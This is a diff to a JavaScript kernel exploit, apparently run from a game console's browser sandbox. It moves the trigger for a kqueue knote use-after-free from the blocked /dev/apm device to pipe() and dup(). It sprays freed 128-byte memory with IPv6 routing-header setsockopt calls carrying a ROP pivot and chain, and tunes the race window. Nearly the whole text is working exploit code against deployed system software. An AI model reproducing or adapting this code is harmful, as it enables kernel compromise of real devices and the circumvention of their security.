@@ -39,7 +39,7 @@ import { int64 } from "./int64.js";
 const S = {
   open: 5, close: 6, ioctl: 54, mprotect: 74, socket: 97, setsockopt: 105,
   getuid: 24, kqueue: 362, kevent: 363, mmap: 477, thr_self: 432,
-  getpid: 20, sysctl: 202, cpuset_getaffinity: 487,
+  getpid: 20, dup: 41, pipe2: 542, sysctl: 202, cpuset_getaffinity: 487,
   cpuset_setaffinity: 488, dynlib_get_list: 592, dynlib_get_info: 593,
 };
 
@@ -729,44 +729,58 @@ function shooter(gad) {
   };
 
   s.take = function (build, room) {
-    /* four ways to come back empty, and telling them apart matters: one is a
-       spent budget, one is a refused open, one is a kernel that would not
-       arm. A bare null names none of them. */
+    /* pipe()+dup() replaces /dev/apm, which Sony blocked from the browser
+       sandbox on 14.04. Same UAF concept: kqueue knote on a fd whose
+       backing object is freed when the last reference closes. */
     this.why = null;
-    if (this.hold("/dev/apm") < 0) {
-      this.why = "the clone node refused to open, errno " + host().errno();
-      return null;
-    }
 
-    /* The ceiling used to be 15. By the second shot this process is
-       already holding some fifty clones of its own, so the free numbers sit
-       above that -- and a search that stops at fifteen finds nothing while
-       reporting "no unused unit", which is true and useless. Look further,
-       and write down why the refusals came. */
-    let unit = -1, watched = -1;
-    const refused = [];
-    for (let u = TUNE.ceiling; u >= 0; u--) {
-      if (STATE.units[u]) continue;
-      const fd = this.hold("/dev/apm" + u);
-      if (fd >= 0) { unit = u; watched = fd; break; }
-      if (refused.length < 4) refused.push(u + ":e" + host().errno());
+    /* Step 1: pipe() — create a fd pair. Try pipe(42) first, pipe2(542)
+       as fallback. pipe() has no libkernel wrapper on some builds, so we
+       look up the stub by number and call it directly. */
+    const pipeBuf = alloc(8);
+    let pipeRv = -1;
+    let pipeR = -1, pipeW = -1;
+    const p42 = stubFor(42);                              /* pipe */
+    if (p42) {
+      pipeRv = host().callAddr(p42, [pipeBuf.at]).i32;
     }
-    if (unit < 0) {
-      this.why = "no apm unit among 0.." + TUNE.ceiling
-                 + " (" + Object.keys(STATE.units).length + " spent, refusals "
-                 + refused.join(" ") + ")";
+    if (pipeRv < 0) {
+      const p542 = stubFor(S.pipe2);                      /* pipe2 */
+      if (p542) {
+        pipeRv = host().callAddr(p542, [pipeBuf.at, 0]).i32;
+      }
+    }
+    if (pipeRv < 0) {
+      this.why = "pipe() and pipe2() both failed, errno " + host().errno();
       return null;
     }
+    pipeR = pipeBuf.dv.getInt32(0, true);
+    pipeW = pipeBuf.dv.getInt32(4, true);
+    say("    [take] pipe read=" + pipeR + " write=" + pipeW);
+    this.devs.push(pipeR);
+    if (pipeW >= 0) this.devs.push(pipeW);
+
+    /* Step 2: dup(pipeR) → doomed fd. The kqueue watches this fd; closing
+       it (after all other references to the pipe are gone) is what frees
+       the knote and opens the race window. */
+    const doomed = sc(S.dup, pipeR).i32;
+    if (doomed < 0) {
+      this.why = "dup() for doomed fd failed, errno " + host().errno();
+      return null;
+    }
+    say("    [take] doomed fd=" + doomed);
+    const watched = doomed;
+
+    const unit = this.fired;
     STATE.units[unit] = true;
     this.fired++;
 
-    const doomed = sc(S.open, cstr("/dev/apm" + unit).at, 0).i32;
-    if (doomed < 0) {
-      this.why = "second open of /dev/apm" + unit + " refused, errno " + host().errno();
+    /* Step 3: kqueue + kevent arm on the doomed fd */
+    const q = sc(S.kqueue).i32;
+    if (q < 0) {
+      this.why = "kqueue() failed, errno " + host().errno();
       return null;
     }
-
-    const q = sc(S.kqueue).i32;
     this.queues.push(q);
     const ev = alloc(32);
     const arm = function () {
@@ -780,75 +794,65 @@ function shooter(gad) {
     };
     const armed = arm();
     if (armed !== 0) {
-      this.why = "kevent would not arm on unit " + unit + ", rv=" + armed
+      this.why = "kevent would not arm, rv=" + armed
                  + " errno " + host().errno();
       return null;
     }
 
-    /* Everything that is not a 128 byte allocation happens before the free.
-       Anything in between lets a foreign consumer take the hole first. */
+    /* ROP chain + body. Body uses IPv6 routing header layout:
+       104 bytes = 13 × 8, ip6r_len=12, ip6r_segleft = len/2 = 6.
+       segleft=0 gets EINVAL from the kernel. */
     const rop = alloc(room || 0x400);
     const frame = alloc(0x100);
     wipe(frame, 0x100);
     const c = makeChain(rop, this.g);
-    c.num(0);                      /* swallowed by the pop in the pivot gadget */
+    c.num(0);
     build(c);
     c.seal();
     pokeAt(frame, 0x38, rop.at);
 
     const body = alloc(TUNE.object);
     wipe(body, TUNE.object);
+    body.u8[1] = 12;                                      /* ip6r_len */
+    body.u8[3] = 6;                                       /* ip6r_segleft */
     pokeAt(body, 0x38, this.g.pivot);
     pokeAt(body, 0x58, frame.at);
 
-    const req = alloc(40);
-    req.dv.setUint32(0, 1, true);
-    req.dv.setUint32(4, 0, true);
-    pokeAt(req, 8, this.sockaddr.at);
-    req.dv.setUint32(16, 16, true);
-    pokeAt(req, 24, body.at);
-    req.dv.setUint32(32, TUNE.object, true);
+    /* Spares via dup() — created before the free, so they are part of the
+       refcount that must drop before doomed becomes the last reference. */
+    for (let i = 0; i < TUNE.spare; i++) {
+      const d = sc(S.dup, pipeR).i32;
+      if (d >= 0) this.devs.push(d);
+    }
 
-    /* The original tapered this to TUNE.spare once sixty clones were out --
-       a saving that suits a quiet game process. Here the three failures that
-       reached this far all sat on a shot that had seeded eight. Seeding
-       happens before the free, so it costs nothing in the window that
-       decides the outcome. */
+    /* Seeds via dup() — same reasoning */
     const want = TUNE.seed;
     for (let i = 0; i < want; i++) {
-      if (this.hold("/dev/apm") < 0) break;
+      const d = sc(S.dup, pipeR).i32;
+      if (d < 0) break;
+      this.devs.push(d);
       STATE.clones++;
     }
 
+    /* Spray sockets: AF_INET6 (28). The setsockopt uses IPPROTO_IPV6 (41)
+       and IPV6_RTHDR (51) with body as the option data, allocating
+       TUNE.object bytes in the 128-byte zone — the same zone the freed
+       knote came from. */
     const socks = [];
     for (let i = 0; i < TUNE.sprays; i++) {
-      const fd = sc(S.socket, 2, 2, 0).i32;
+      const fd = sc(S.socket, 28, 2, 0).i32;
       if (fd < 0) break;
       socks.push(fd);
     }
 
-    /* The window: from the free to the last spray. In the Lua host each of
-       these is a cheap syscall; here every one is a ROP call -- lay out a
-       stack, bend a pivot cell, trip Math.expm1, put the cell back. Nothing
-       may be printed inside it, so the number is only reported afterwards. */
     const hh = host();
     const stub = stubFor(S.setsockopt);
-    /* One entry per batch instead of one per socket. One entry per socket
-       was measured at 119 us, so 126 of them held the hole open for 15 ms;
-       batched it is 0 to 1 ms, which is where the Lua host already was.
-       Batches are sized to the host's rop stack (0x2000) -- twelve slots a
-       call, and room for the epilogue. */
-    /* How many fit in one entry is a property of the host's rop stack, not
-       of this console's speed -- a slower machine wants the same answer, just
-       fewer entries would help it more. The stack size is the host's own
-       constant, so ask instead of assuming: build the largest batch it
-       accepts, once, outside the window. */
     if (STATE.batch === undefined && hh.prepareMany && stub) {
       STATE.batch = 0;
       for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
         try {
           const probeCalls = [];
-          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
+          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 41, 51, body.at, TUNE.object]]);
           hh.prepareMany(probeCalls);
           STATE.batch = n; break;
         } catch (e) { /* too big for its stack, try smaller */ }
@@ -859,30 +863,33 @@ function shooter(gad) {
     const prepared = [];
     if (batch) {
       const calls = [];
-      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
+      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 41, 51, body.at, TUNE.object]]);
       for (let i = 0; i < calls.length; i += batch) {
         prepared.push(hh.prepareMany(calls.slice(i, i + batch)));
       }
-      /* warm the path: the first entry of a run paid 19 ms where the rest
-         paid 4, and that difference has no business being inside the window */
       hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
     }
 
+    /* The window: free the whole pipe, then spray. Closing only doomed
+       leaves pipeR, pipeW and the seed/spare dups holding the file, so
+       the knote survives. Close every reference first, then doomed last. */
+    for (let i = 0; i < this.devs.length; i++) {
+      try { sc(S.close, this.devs[i]); } catch (eCl) { }
+    }
+    this.devs.length = 0;
+    try { sc(S.close, doomed); } catch (eDm) { }
+
     const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-    sc(S.close, doomed);
     if (batch) {
       for (let i = 0; i < prepared.length; i++) hh.runPrepared(prepared[i]);
     } else {
-      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
+      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 41, 51, body.at, TUNE.object);
     }
     const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
     this.window = t1 - t0;
     this.batched = batch;
-    /* should the hole have stayed empty, a fresh clone drops a real pointer
-       in, which makes the second arm() merely useless instead of fatal */
-    for (let i = 0; i < TUNE.spare; i++) this.hold("/dev/apm");
-
     this.sprayed = socks.length;
+
     const r = arm();
     for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
     say("    window " + this.window.toFixed(2) + " ms for " + socks.length
@@ -1891,7 +1898,7 @@ export function probeAfterglow(ctx) {
 
   const socks = [];
   for (let i = 0; i < TUNE.sprays; i++) {
-    const fd = sc(S.socket, 2, 2, 0).i32;
+    const fd = sc(S.socket, 28, 2, 0).i32;               /* AF_INET6 */
     if (fd < 0) break;
     socks.push(fd);
   }
@@ -1902,21 +1909,13 @@ export function probeAfterglow(ctx) {
      win -- the sockets are closed again right after. */
   if (socks.length) {
     const body = alloc(TUNE.object); body.u8.fill(0);
-    const req = alloc(40);
-    req.dv.setUint32(0, 1, true);
-    pokeAt(req, 8, alloc(16).at);
-    req.dv.setUint32(16, 16, true);
-    pokeAt(req, 24, body.at);
-    req.dv.setUint32(32, TUNE.object, true);
-    /* Measure it the way the real run does it: batched and prebuilt.
-       Unbatched, the probe reported 16 ms where the run sits under one -- a
-       number pointing the wrong way is worse than no number. */
+    body.u8[1] = 12; body.u8[3] = 6;                     /* ip6r routing hdr */
     const stub = stubFor(S.setsockopt);
     const nb = (host().prepareMany && host().runPrepared && stub) ? (STATE.batch || TUNE.batch) : 0;
     let t0, t1;
     if (nb) {
       const calls = [];
-      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
+      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 41, 51, body.at, TUNE.object]]);
       const prepared = [];
       for (let i = 0; i < calls.length; i += nb) {
         try { prepared.push(host().prepareMany(calls.slice(i, i + nb))); }
@@ -1932,7 +1931,7 @@ export function probeAfterglow(ctx) {
     }
     if (out.window === undefined) {
       t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
+      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 41, 51, body.at, TUNE.object);
       t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
       out.window = (t1 - t0).toFixed(1) + " ms, one entry each (no batching)";
     }
@@ -1940,7 +1939,7 @@ export function probeAfterglow(ctx) {
 
   for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
   if (socks.length < TUNE.sprays) {
-    no("only " + socks.length + " udp sockets, " + TUNE.sprays + " is a hard floor");
+    no("only " + socks.length + " inet6 sockets, " + TUNE.sprays + " is a hard floor");
   }
 
   out.ok = out.reasons.length === 0;
@@ -2092,7 +2091,7 @@ async function attempt(ctx, opts) {
     if (shot.why) say("  why: " + shot.why);
     if (!found) {
       if (r === null && shot.sprayed === 0) {
-        say("    no free apm unit left -- this boot is spent, reboot the console.");
+        say("    pipe/dup failed -- this boot may be spent, reboot the console.");
       } else {
         say("    the spray did not take");
         STATE.retry = true;
